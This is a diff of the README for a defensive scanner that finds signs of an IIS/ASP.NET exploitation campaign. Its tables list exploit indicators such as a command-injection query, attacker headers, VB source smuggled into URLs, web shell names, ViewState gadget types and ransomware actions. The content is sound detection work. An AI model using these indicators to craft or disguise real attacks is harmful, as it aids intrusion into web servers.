-| Headers `X-C` (command; Lupovis saw it too), `X-F` (file to read back), `X-S: k7d2x` (module trigger), `X-Implant-Token`, reply header `X-NemesIIS` | Only visible as custom log fields (`NEM-HTTP-008`). `X-Token` (a public exploit) is not matched: applications use that name for their own tokens | HL, LV |
+| Headers `X-C` (command; Lupovis saw it too), `X-F` (file to read back), `X-S: k7d2x` (module trigger), `X-Implant-Token`, reply header `X-NemesIIS` | Only visible as custom log fields (`NEM-HTTP-011`; `X-NemesIIS` in the reply `NEM-HTTP-008`). `X-Token` (a public exploit) is not matched: applications use that name for their own tokens | HL, LV |
 | User-Agent `iis-scan/1.0` | Scanner of the WinHost crew (`NEM-HTTP-007`, Info / Low) | LV |
 | `c=<command>` in the query, such as `c=whoami+>+%TEMP%nms659634.txt` | Command passed in parameter `c` (Medium) | HL |
 | `AppContextSwitches` / `_useLegacyPathHandling` in the URL | Payload that switches off legacy path handling from inside the worker process | HL |
@@ -482,21 +547,21 @@ Running `whoami` or `net user` is never on its own a sign of compromise.
 | `...` (three or more dots) path segments, followed by `/` or `\`; stems of 250+ characters; very long runs of one character | Exploit requests | FE, H, AW |
 | `Shared Sub New`, `HttpContext.Current`, `__ctrl` in the URL (spaces may appear as `+`) | VB source smuggled in the path | H, AW |
 | VB directives in the URL: `#If`, `#Const`, `#End If`, `#ExternalSource`, also as `%23` (Medium) | Both December 9 exploit sources Field Effect compared sent `#If+P=0` and `#Const+P=1` with `Shared+Sub+New` and `Sub+R(__ctrl)`; Arctic Wolf shows the same frame ending in `#EndIf` | FE (update 8), AW |
-| `@NEM@` or `%40NEM%40`, `__nem_` (UB), `NEMESISEND` (TN) in a logged request (Medium) | PoC markers that only community detection packs report; not checked against the exploit code | UB, TN |
-| `X-VulTriggered` or `hackedhacked` in the URL (High) | Marker of the public PoC: the injected code sets `X-VulTriggered: True` or `X-Marker: hackedhacked` on the reply | AW |
+| `@NEM@` or `%40NEM%40`, `__nem_` (UB), `NEMESIISEND` (SO) or `NEMESISEND` (TN) in a logged request (Medium) | Markers from one source each; not checked against the exploit code | UB, SO, TN |
+| `X-VulTriggered` or `hackedhacked` in the URL | Marker of the public PoC: the injected code sets `X-VulTriggered: True` or `X-Marker: hackedhacked` on the reply | AW |
 | Probe paths `nemesiis-probe.aspx`, `NonexistantProbe.aspx.js`, `Probe.ashx`, `iisstart.htm.js` (Medium) | Targets of exploit probes; not necessarily files | AW |
-| Reply header `X-VulTriggered`; headers `X-Proof`, `X-Whoami`, `X-Out` | Only visible as custom log fields (`NEM-HTTP-008`). `X-Rid` is not matched: applications use that name for request ids | AW |
+| Reply header `X-VulTriggered`; headers `X-Proof`, `X-Whoami`, `X-Out` | Only visible as custom log fields (`NEM-HTTP-008` in the reply, `NEM-HTTP-011` in a request). `X-Rid` is not matched: applications use that name for request ids | AW |
 | Requests to `w<8 hex>.aspx`, `_vti_<6 hex>.aspx`, `svc_<6>.aspx`, `settings_prod_*.aspx`, `nxw3b.aspx`, `inject_memshell.aspx`, `win_upd.aspx`, `resp1a2b3.aspx`, `nms_k7p.aspx` | Web shell use | FE, H, K, EL, CY, SO, AW |
 | Requests to `ant.aspx`, `lib_<random>.aspx`, `default_<4 letters>.ashx` or any `.q7x` page (Medium: one vendor each, or a short name) | Reported web shells | AW, FE, HL, SR |
 | HTTP status 888 (`NEM-HTTP-010`, Medium) | A scanner's successful probe returned 888 with `X-Marker: hackedhacked`. IIS has no status 888: code injected into the page set it | A |
-| Header `X-ATOUXL` | Carries the Sorry loader's payload URL. Only visible as a custom log field (`NEM-HTTP-008`) | U42 |
+| Header `X-ATOUXL` | Carries the Sorry loader's payload URL. Only visible as a custom log field (`NEM-HTTP-011`). Unit 42 later saw the name change on every run (`X-BEEWOS`, `X-XPRKPD`, `X-JBWHIR`: `X-` and six random capitals) and advises not to rely on it, so this name finds one run only | U42 |
 | Requests to `o_<6 chars>.txt` | Attacker reading command output back | FE, H |
 | `NemesIIS` in a user agent | Public PoC tools (attackers can change it) | TS |
-| `CSharpCodeProvider`, `CompileAssemblyFromSource` in the URL | C# compiled in memory by a SharePoint machine-key stealer (part of "VB source in the URL", High) | LV |
+| `CSharpCodeProvider`, `CompileAssemblyFromSource` in the URL | C# compiled in memory by a SharePoint machine-key stealer (part of "VB source in the URL") | LV |
 | `/nx.aspx`, `/Nxploited.aspx`, `/z1.aspx` to `/z9.aspx`, `/payload.aspx`, `/cache_y3rso1.aspx` | Requests for single-vendor shell names (Medium) | LV, SR |
-| `/nms<hex>.txt` | Command output read back (High) | HF, HL |
+| `/nms<hex>.txt` | Command output read back | HF, HL |
 | `%u0022`, `%uff0c` in the URL path | A plain quote or a full-width comma, %u-encoded (Medium: one source) | FI |
-| `X-NxD`, `X-NMSX` (reply); `X-K`, `X-Op`, `X-Exe`, `X-Args`, `X-Dst` (request), where a site logs them | Exploit and loader headers (`NEM-HTTP-008`) | LV, SR |
+| `X-NxD`, `X-NMSX` (reply); `X-K`, `X-Op`, `X-Exe`, `X-Args`, `X-Dst` (request), where a site logs them | Exploit and loader headers (reply `NEM-HTTP-008`, request `NEM-HTTP-011`) | LV, SR |
 
 IIS may write spaces as `+`, replace Unicode with `?` and drop cookieless segments such as
 `/(X(A))/`; use HTTPERR, proxy and WAF logs as well (FE). Status codes do not show whether an
@@ -514,8 +579,9 @@ its left can be forged.
 
 These rules are **engineering heuristics**, not vendor signatures. Each looks for a *combination* of
 features in a normalized IIS request, never a single generic keyword, and reports an
-**ExploitationAttempt** - never confirmed execution. HTTP status is deliberately not an input (a 200
-does not mean the attempt worked), except in `NEM-HTTP-009`, where a status sequence is the pattern, and `NEM-HTTP-010`, where only injected code can set the status. Regular expressions run under a 2-second budget and fail closed,
+**ExploitationAttempt** - never confirmed execution. The exceptions are `NEM-HTTP-008`, a header in the server's reply,
+and `NEM-HTTP-010`, a status only injected code can set: the server wrote those. HTTP status is deliberately not an input (a 200
+does not mean the attempt worked), except in `NEM-HTTP-009`, where a status sequence is the pattern, and `NEM-HTTP-010`. Regular expressions run under a 2-second budget and fail closed,
 so a crafted request cannot hang the scan. The matched labels are written to the `MatchedIndicators`
 report column.
 
@@ -523,15 +589,16 @@ report column.
 |---|---|---|---|---|
 | NEM-HTTP-001 | VB.NET compilation injection | A conditional-compilation (`#If`/`#Const`/`#ExternalSource`) or `Shared Sub New` token **plus** >=1 of: Unicode control characters, an ASP.NET compile path (WinSxS, `Temporary ASP.NET Files`, `App_Code`, `default.aspx`, `logon.aspx`), or an evasion structure (traversal, cookieless, double-encoding) | Medium / Moderate | Needs the anchor token and >=2 indicators, so a URL that merely mentions one keyword does not fire |
 | NEM-HTTP-002 | HTTP response manipulation | >=2 distinct server-side response calls (`HttpContext.Current.Response`, `Response.Headers/Write/Flush/End/AddHeader/AppendHeader/Clear`) in one request | Medium / Moderate | A single `Response.Write` in normal app code is ignored; two or more inside a request URL is abnormal |
-| NEM-HTTP-003 | Calculated-output execution check | A response-writing or marker-header context **and** a large arithmetic expression carried in the request (the value is never evaluated) | High / High | A benign URL containing both a response call and multi-digit arithmetic is very unlikely |
+| NEM-HTTP-003 | Calculated-output execution check | A response-writing or marker-header context **and** a large arithmetic expression carried in the request (the value is never evaluated) | Medium / High | A benign URL containing both a response call and multi-digit arithmetic is very unlikely. The request asks for the sum; only the reply would show it, so this is an attempt |
 | NEM-HTTP-004 | Cookieless traversal | A cookieless-session element `(X(...))` **plus** encoded/repeated traversal or repeated separators | Medium / Moderate | Cookieless ASP.NET alone does not fire; traversal must be present too |
 | NEM-HTTP-005 | Suspicious ASP.NET target variation | >=3 of: WinSxS, an architecture token (`x86`/`amd64`/`wow64`), an ASP.NET target, repeated separators, or embedded VB source | Medium / Moderate | Requires three independent signals, to keep normal apps quiet |
 | NEM-HTTP-006 | Dynamic response-marker header | A `Response.AddHeader/AppendHeader/Headers` call **and** a custom `X-...` marker header of any value | Medium / Moderate | Matches the behaviour (setting a custom header), not the specific `X-Marker` / `X-NemesIIS` names seen in telemetry, so it is not defeated by renaming them |
 | NEM-HTTP-007 | Community-reported scanner User-Agent | The User-Agent names a NemesIIS tool: any `nemesis-` or `nemesiis-` name (`Nemesis-Killworld-Go`, `NemesIIS-Killworld-Go/1.0` (R7), `nemesiis-cve-2026-142748-weaponized`, `nemesiis-exec` (360), `nemesiis-go` (HL) and others) `Sploitus.agency` (HL) or `iis-scan/` (LV) | Info / Low | **Community-observed only.** User-Agents are trivially spoofed; this is context, never attribution. The benign Firefox/Chrome UAs reported alongside do not fire |
-| NEM-HTTP-008 | Exploit or implant header logged | The site logs `X-Cmd` (NA, 360), `X-P`, `X-Marker`, `X-NT` (360), `X-C` (HL, LV), `X-F`, `X-S`, `X-Implant-Token`, `X-NemesIIS` (HL), `X-VulTriggered`, `X-Proof`, `X-Whoami` or `X-Out` (AW), `X-ATOUXL` (U42) as a custom field (`X-Cmd`, `cs(X-Cmd)`, `sc(X-NT)` and so on) and a request carries a value. Standard IIS logs do not record request headers: the coverage table then says "Not configured", and no finding is not a clean result | High / Moderate | A site that uses its own header with one of these names |
+| NEM-HTTP-008 | Exploit or implant header in the reply | The site logs one of the headers below as a **response** header (`sc(X-NT)`, or an IIS 8.5+ custom field whose `sourceType` in `applicationHost.config` is `ResponseHeader`) and a reply carries a value: the server wrote it | High / Moderate, `PostExploitationActivity` | A site that uses its own header with one of these names |
+| NEM-HTTP-011 | Exploit or implant header sent by a client | The same headers as a **request** header (`cs(X-Cmd)`, a `RequestHeader` custom field), or under a field name whose side is not known (`X-Cmd` without `cs()` or `sc()` and no matching entry in `applicationHost.config`, as with `-LogPath`): `X-Cmd` (NA, 360), `X-P`, `X-Marker`, `X-NT` (360), `X-C` (HL, LV), `X-F`, `X-S`, `X-Implant-Token`, `X-NemesIIS` (HL), `X-VulTriggered`, `X-Proof`, `X-Whoami`, `X-Out` (AW), `X-ATOUXL` (U42), `X-NxD`, `X-NMSX` (LV), `X-K`, `X-Op`, `X-Exe`, `X-Args`, `X-Dst` (SR). Standard IIS logs record no custom header: the coverage table then says "Not configured", and no finding is not a clean result | Medium / Moderate, `ExploitationAttempt` | A client chooses its headers, so this shows an attempt, not that the implant answered |
 | NEM-HTTP-009 | IIS2Bleed (CVE-2026-145705) attempt (EL) | One client (and server address) sends a GET for an 8.3 short name (`~` and a digit, such as `/WEB~1.CON`) answered 404 with Win32 status 0, and gets a 206 with Win32 status 998 within 30 s before or after. One row per client, with the count | Medium / Low | An HTTP.sys bug, not NemesIIS. Needs the `sc-win32-status` field (on by default). Shows an attempt, not that data leaked; the protocol (HTTP/2 or HTTP/3) is not checked |
 | NEM-HTTP-010 | HTTP status 888 (A) | The reply has HTTP status 888 | Medium / Moderate, `PotentialExecutionArtifact` | IIS has no status 888; only code in a page can set it. An application that uses 888 for its own replies would match |
-| NEM-CORR-001 | Related exploitation sequence | >=2 suspicious requests from one client IP within the correlation window (default 15 min, `-CorrelationMinutes`) | Medium, or High if the cluster contains a High request | Correlates by IP and time only; overlapping host-process telemetry is noted as timing overlap, not proof of causation. In-process execution can leave no child process |
+| NEM-CORR-001 | Related exploitation sequence | >=2 suspicious requests from one client IP within the correlation window (default 15 min, `-CorrelationMinutes`) | Medium, or High if the cluster contains a High request; the evidence type is that of its most severe request | Correlates by IP and time only; overlapping host-process telemetry is noted as timing overlap, not proof of causation. In-process execution can leave no child process |
 
 ### Host rules
 
@@ -542,24 +609,24 @@ report column.
 | NEM-ARTEX-002 | Compile-and-execute chain | `w3wp.exe` starts `vbc.exe`, and within 120 s the same `w3wp.exe` (by parent PID) or the compiler starts a shell or recon tool; an `App_Web_*.dll` written near that time is reported as observed, not observed, or not observable | High / Moderate (links inferred from PID and time) | The generic CVE-2026-142748 footprint (MSB); a compile alone is normal and does not fire |
 | NEM-ARTEX-003 | Web-shell placement | `sh.aspx` in a web root, rated by how many agree: new in the window, Office Web Apps web root, `srv.exe` (or a command naming `sh.aspx`) seen | Medium / Low (none) to High / High (all three) | Both names are common |
 | NEM-ARTEX-004 | Post-exploitation reconnaissance | Vault references, `IPC` / `NETLOGON` / `SYSVOL` share access, the local Azure Arc identity endpoint, potato tools (any `*potato*.exe`, HL) (harvest categories) | High from `w3wp.exe`; potato tools always High; the rest Info otherwise | Everyday admin work when a person runs it |
-| NEM-AUDIT-001 | Carrier read, then compile (H) | Event 4663: `w3wp.exe` reads WinSxS `default.aspx`, then within 10 s in the same logon session `w3wp.exe` or `vbc.exe` writes `App_Web_*.dll`, `.vb`, `.cmdline` or `.rsp` under `Temporary ASP.NET Files` | High / High, `ExploitationAttempt` | Needs file auditing (SACLs) on both paths; most servers have none. The read alone stays a High finding as in 2.x; Huntress rates it Medium |
+| NEM-AUDIT-001 | Carrier read, then compile (H) | Event 4663: `w3wp.exe` reads WinSxS `default.aspx`, then within 10 s in the same logon session `w3wp.exe` or `vbc.exe` writes `App_Web_*.dll`, `.vb`, `.cmdline` or `.rsp` under `Temporary ASP.NET Files` | High / High, `PotentialExecutionArtifact`, when the server ran the unpatched code at the time of the read; otherwise Medium / Moderate, `ExploitationAttempt`, with "outcome unknown" (or "probably a blocked attempt" once the fix was active) | Needs file auditing (SACLs) on both paths; most servers have none. The read alone is Medium, as Huntress rates it: a request made IIS open the page |
 | NEM-AUDIT-002 | ASP.NET compiler writes (H) | Event 4663: `w3wp.exe` or `vbc.exe` writes (`%%4417`, `%%4418`) generated code under `Temporary ASP.NET Files`; one summary with the count and the time range | Medium / Low | A normal first compile after a deploy or recycle writes the same files: compare the times with the requests in the IIS log |
 | NEM-AUDIT-003 | ASP.NET key registry read (H) | Event 4663 on a key under `\Microsoft\ASP.NET\` read by `reg.exe`, `powershell.exe` or `pwsh.exe` (query a value `%%4416`, enumerate subkeys `%%4419`) | Medium / Moderate; at most 50 rows | Needs registry auditing on the key. `w3wp.exe` reading its own keys is normal and not matched; other tools are not matched |
 | NEM-AV-001 | Microsoft Defender names (MSB; Microsoft 2022) | A Defender detection in the window whose name Microsoft gave this campaign (`Exploit:Script/IISNemes.*`, `Behavior:Win32/SuspSharePointInstance.G`, `SharePointLoadShell.G`), CVE-2026-105519 (`Exploit:Win32/IISMemLeak.*`, `Exploit:Script/IISLeak.*`) or IIS module backdoors and web shells (`Backdoor:MSIL/SuspIISModule.*`, `OWAStealer.*`, `GodZillaMod.*`, `Godzela`, `Behavior:Win32/SuspGacInstall.*`, `Trojan:Win32/WebShellTerminal`); or any other detection whose file is under `inetpub`, `wwwroot` or `Temporary ASP.NET Files`, or that Defender saw in `w3wp.exe` (UB). Read from the Defender cmdlets, or from Defender's event log (1116, 1117) when they cannot be used | NemesIIS and backdoor names, and detections in the web server: High / Moderate; CVE-2026-105519: Medium / Moderate. Other detections stay Medium without a rule ID | The backdoor and web-shell names are classes, not NemesIIS attribution. A web root in another folder is not recognised |
-| NEM-CACHE-001 | Exploit breakout in the compile cache (H, EL) | In `Temporary ASP.NET Files` or a site's `<compilation tempDirectory>`, written in the window: a `.vb` file with the carrier path, `Shared Sub New` writing the response, a U+2028 line break, a curly quote and two of `#If P=0`, `Sub R(__ctrl)`, `#Const P=1`, `#EndIf` (UTF-8 or UTF-16); or a `.compiled` record whose `virtualPath` closes the VB directive (`",1)` or `&quot;,1)`, a type suffix allowed) and then breaks the line (U+2028, U+2029, U+0085 or an escaped line feed) | High / High, `PotentialExecutionArtifact` | Only finds files that still exist: the cache can be cleared, so an empty cache proves nothing. Generated DLL hashes are not stable and are not used |
+| NEM-CACHE-001 | Exploit breakout in the compile cache (H, EL) | In `Temporary ASP.NET Files` or a site's `<compilation tempDirectory>`, written in the window: a `.vb` file with the carrier path, `Shared Sub New` writing the response, a U+2028 line break, a curly quote and two of `#If P=0`, `Sub R(__ctrl)`, `#Const P=1`, `#EndIf` (UTF-8 or UTF-16); or a `.compiled` record whose `virtualPath` closes the VB directive (`",1)` or `&quot;,1)`, a type suffix allowed) and then breaks the line (U+2028, U+2029, U+0085 or an escaped line feed) | High / High, `PotentialExecutionArtifact`. A `.compiled` record is High only when it was written while the server ran the unpatched code, otherwise Medium (outcome unknown): the record keeps the requested path also when the fix stopped the code in it | Only finds files that still exist: the cache can be cleared, so an empty cache proves nothing. Generated DLL hashes are not stable and are not used |
 | NEM-RAT-001 | RAT command and control (NA) | The owner GUID (High confidence) or `X-Bot-Secret` (Moderate) in a command line or script block; also flags a service, task, Run value or running process that carries them | High | `bots/register` alone is not matched (common path) |
 | NEM-HASH-001 | Known malicious file | SHA-256 matches a listed hash | High / High, `ConfirmedArtifact` | Confirms the file, not the vulnerability used |
 | NEM-IIS-001 | IIS configuration tampering (SG, EL, MS22) | In `applicationHost.config` or a `web.config`: `httpLogging dontLog="true"`; `logFile enabled="false"` on a site or in `siteDefaults`; a handler for image or static files with a `type`, a `scriptProcessor` or a module other than `StaticFileModule`; an ISAPI filter outside Windows; a managed module whose type is not `System.*` or `Microsoft.*`; a native module outside Windows and Program Files or not validly signed; a module named `FmMod`, or an extension other than `.aspx` mapped to ASP.NET pages (SR) | Logging off: Medium, High when the file changed in the window. Handlers, filters, native modules, `FmMod`, page mappings: Medium. Managed modules: Info, Medium when the file changed in the window | Third-party modules and handlers are common: compare with a known-good list. Windows' own native modules are catalog-signed, which counts as signed |
 | NEM-IIS-002 | IIS configuration events (SG, SP, MS22) | `Microsoft-IIS-Configuration/Operational` 29: `httpLogging/@dontLog` set to `true`, a module added that is not one of the 13 built-in modules SigmaHQ lists, or a module removed; 50: changes committed (one count); Application 2282 from IIS: a module DLL failed to load (one row per DLL) | Logging off: High. Module added: Medium. Module removed: Info (SigmaHQ: low). 2282: Medium / Low | The log is off by default. 2282 repeats until the module failure is fixed, and a broken install causes it too |
 | NEM-IIS-003 | IIS tampering commands (SG, EL, MS22) | HTTP logging switched off, an IIS module or GAC install, app pool passwords or connection strings read out, IIS or HTTPERR logs deleted (harvest categories, any parent) | Logging off: always High. The rest: High from `w3wp.exe`, Medium otherwise | Admins install modules, read app pool settings and clean up old logs |
-| NEM-NET-001 | Network indicator | Connection, DNS, hosts file or firewall log entry for a listed IP or domain | High / Moderate; `filebin.net`, `files.catbox.moe` or a scanner IP on a shared range (360, HL) alone: Medium / Low | Addresses change hands |
+| NEM-NET-001 | Network indicator | Connection, DNS, hosts file (comment lines are skipped) or firewall log entry for a listed IP or domain; a 1316 from a listed address | This server connecting out (Sysmon 3, DNS cache, hosts file, a firewall `SEND` line, also when dropped): High / Moderate. Inbound (a firewall `RECEIVE` line, a 1316) or no direction in the log: Medium. Live connection: High only when its process is itself a finding, otherwise Medium. `filebin.net`, `files.catbox.moe` or a scanner IP on a shared range (360, HL) alone: Medium / Low | Addresses change hands. The firewall log is read with its own `#Fields:` line, in local time |
 | NEM-PERSIST-001 | Run-key indicator name | Run value `WinComponent`, `WinHealthMonitor`, `WinHost` (EL), `suFvKXWtWck` (A) or `WinNetCacheSvc` (AW) | High / Moderate | Name only |
-| NEM-RANSOM-001 | Ransomware artefacts (360, AW) | `svchost.<random>.exe` in System32 or SysWOW64; files ending `.wxx` (Weaxor), `.sorry`, `.tmpab` (AW) or `.tmpac` (H, U42) in Temp folders or web roots | Fake svchost: High / Moderate (its hash is checked too); extensions: High / High | Windows never uses a dotted `svchost` name; the extensions are only looked for where the script already walks |
+| NEM-RANSOM-001 | Ransomware artefacts (360, AW) | `svchost.<random>.exe` in System32 or SysWOW64; files ending `.wxx` or `.rox` (Weaxor; `.rox` and `C:\bootmgr.rox` from SO), `.sorry`, `.tmpab` (AW) or `.tmpac` (H, U42) in Temp folders or web roots | Fake svchost: High / Moderate (its hash is checked too); extensions: High / High | Windows never uses a dotted `svchost` name; the extensions are only looked for where the script already walks |
 | NEM-RANSOM-002 | Ransomware preparation (360) | Shadow copy or backup deletion; database service stop, log clearing, Defender switched off or the High performance power plan (harvest categories) | Deletion: High from any parent; tampering: High from `w3wp.exe`, Medium otherwise | Admins stop SQL Server and clear logs during maintenance |
 | NEM-RANSOM-003 | Logs cleared, protection off (360) | System 104 / Security 1102 (a log was cleared), Defender 5001 / 5010 / 5012 (protection switched off) | Medium; High when two or more different logs are cleared within 10 minutes | Admins clear a log now and then |
 | NEM-SHELL-001 | Web shell reply fields (HR) | A web file new or changed in the window, or a compiled file in `Temporary ASP.NET Files` written in the window, contains both `x64proc=` and `x64os=` (ASCII or UTF-16) | High / Moderate | Older web files are not read, so a shell placed before the window is missed. A diagnostics page that prints these two names would fire |
 | NEM-SQL-001 | SQL Server command execution (360) | `sqlservr.exe` starts a shell or script host; Application 15457 switches `xp_cmdshell`, `Ole Automation Procedures`, `clr enabled` or `external scripts enabled` from 0 to 1 | Shell: High / Moderate; option: Medium / Moderate | Some admin tools use `xp_cmdshell` |
-| NEM-VS-001 | ViewState deserialized with the server's key (SA) | Application 1316 or 1309 names a ysoserial.net gadget type: `TextFormattingRunProperties`, `ActivitySurrogateSelector`, or `ObjectDataProvider` with `ViewState`, `LosFormatter` or `ObjectStateFormatter` in the same message. At most 20 events are listed | High / Moderate, `PotentialExecutionArtifact` | Applications do not name these types. The project's own heuristic, from SA's pack, not a vendor signature. Rotate the machine keys |
+| NEM-VS-001 | ViewState deserialized with the server's key (SA) | Application 1316 or 1309 names a ysoserial.net gadget type: `TextFormattingRunProperties`, `ActivitySurrogateSelector`, or `ObjectDataProvider` with `ViewState`, `LosFormatter` or `ObjectStateFormatter` in the same message. The lines where ASP.NET copies request data (`Client IP`, `Port`, `Referer`, `Path`, `User-Agent`, `ViewState`, `Request URL`, `Request path`, `User host address`, `User`) are left out first. At most 20 events are listed | Medium / Low, `PotentialExecutionArtifact` | Applications do not name these types, but an exception message can still quote client text (a page name, for example). The project's own heuristic, from SA's pack, not a vendor signature. Read the exception: when it names the type as the type being read, rotate the machine keys |
 
 The behavioural rules are derived from publicly reported NemesIIS behaviour (Field Effect, Huntress,
 Rapid7, TrustedSec and others in [SOURCES.md](SOURCES.md)) but are the project's own detection
@@ -572,16 +639,16 @@ disable an individual rule if a specific application trips it.
 |---|---|
 | Security 4688 / Sysmon 1 | Process started by `w3wp.exe` |
 | Security 4663 | `w3wp.exe` read WinSxS `default.aspx` (FE); compiler writes in `Temporary ASP.NET Files` and `reg.exe` or PowerShell reading the ASP.NET key registry (`NEM-AUDIT-001` to `003`, H). Needs file and registry auditing set beforehand |
-| Security 4720 / 4732 | Local account created (`svc_iis*` is an IoC) / member added to Administrators or Remote Desktop Users (A) |
+| Security 4720 / 4732 | Local account created (`svc_iis*` and `nmsadm` are IoCs) / member added to Administrators or Remote Desktop Users (A) |
 | System 7045 / Security 4697 | Service installed |
 | Security 4698 / TaskScheduler 106 | Scheduled task created. A task with an indicator name keeps that rating (the Sorry ransomware task deletes itself, so these events may be its only trace) |
 | PowerShell 4104 | Script block (download cradles, harvesting) |
-| Application 1316 | ViewState verification failed (forged ViewState with stolen/old key). One row per source address; Info when all its failures fall within 24 hours after the machine key last changed (EL). A ysoserial.net gadget type in the text is `NEM-VS-001` (SA) |
+| Application 1316 | ViewState rejected: a forged ViewState, a page kept open across a key change, or malformed input. The event does not show whether the machine-key check was reached. One row per source address, Medium (also from a listed address, which is marked); Info when all its failures fall within 24 hours after the machine key last changed (EL). A ysoserial.net gadget type in the text is `NEM-VS-001` (SA) |
 | System 104 / Security 1102 | An event log was cleared (`NEM-RANSOM-003`) |
 | Defender 5001 / 5010 / 5012 | Real-time protection or scanning switched off (`NEM-RANSOM-003`) |
 | Defender 1116 / 1117 | Malware detected / action taken: the detection history for `NEM-AV-001` when the Defender cmdlets cannot be used (UB) |
 | Application 15457 | SQL Server option changed: `xp_cmdshell` and similar switched on (`NEM-SQL-001`) |
-| Application 1309 | ASP.NET error "Cannot use a leading .. to exit above the top directory": the exploit's traversal reached ASP.NET (HL, citing a public IOC set). One summary, Medium / Low; High when a listed IP sent it. English message text only. A ysoserial.net gadget type in any 1309 is `NEM-VS-001` (SA) |
+| Application 1309 | ASP.NET error "Cannot use a leading .. to exit above the top directory": the exploit's traversal reached ASP.NET (HL, citing a public IOC set). One summary, Medium / Low (Medium / Moderate when a listed IP sent it). English message text only. A ysoserial.net gadget type in any 1309 is `NEM-VS-001` (SA) |
 | IIS-Configuration/Operational 29 / 50 | IIS configuration changed: 29 names the setting and its new value (logging off, module added or removed), 50 only says a change was committed (`NEM-IIS-002`; SG, MS22). Off by default |
 | Application 2282 | An IIS module DLL failed to load (`NEM-IIS-002`, SP) |
 
@@ -612,6 +679,8 @@ never show in the installed-update list, and an installed update only counts aft
 Windows Server 2012 and 2012 R2 have no row in Microsoft's table: no fix is listed. The related
 HTTP.sys bug CVE-2026-145705 ("IIS2Bleed") is fixed by the December Windows cumulative update,
 not by the .NET update. It leaks `web.config` (including an explicit `machineKey`) over HTTP/2 or HTTP/3, and patching does not
-invalidate keys that already leaked. MSRC still says it is not exploited. Talos, Unit 42, Wiz and Elastic describe the requests
+invalidate keys that already leaked. MSRC still says it is not exploited. Lupovis (2026-12-14) has data from one crew that ran
+it over HTTP/3 against internal IIS servers of a victim it already controlled, two to three days after the patch; whether a key
+leaked there is not known. Internal IIS servers need the update too, not only those that face the internet. Talos, Unit 42, Wiz and Elastic describe the requests
 (an 8.3 short name such as `WEB~1.CON` answered 404, then multi-range requests answered 206 over HTTP/2 or HTTP/3) but publish
 no IPs or hashes. The script reports Elastic's pattern as an attempt, `NEM-HTTP-009` (see [SOURCES.md](SOURCES.md)).
